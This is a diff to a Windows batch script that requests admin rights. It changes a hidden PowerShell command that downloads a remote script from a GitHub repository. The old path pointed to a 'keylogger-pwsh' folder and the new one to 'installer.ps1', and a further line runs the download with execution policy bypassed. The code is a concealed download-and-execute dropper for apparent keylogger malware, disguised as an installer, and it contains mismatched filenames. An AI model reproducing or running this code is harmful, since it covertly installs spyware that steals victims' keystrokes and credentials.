@@ -29,5 +29,5 @@ if '%errorlevel%' NEQ '0' (
     CD /D "%~dp0"
 
 REM you can remove the 'powershell' to get an admin CMD
-powershell powershell.exe -windowstyle hidden "Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/zxailfelsmvf-glitch/AK01-Pacman/refs/heads/main/keylogger-pwsh/p.ps1' -OutFile 'instller.ps1'"
+powershell powershell.exe -windowstyle hidden "Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/zxailfelsmvf-glitch/AK01-Pacman/refs/heads/main/Files/installer.ps1' -OutFile 'instller.ps1'"
 powershell Start-Process windowstyle hodden -ep bypass "installer.ps1"
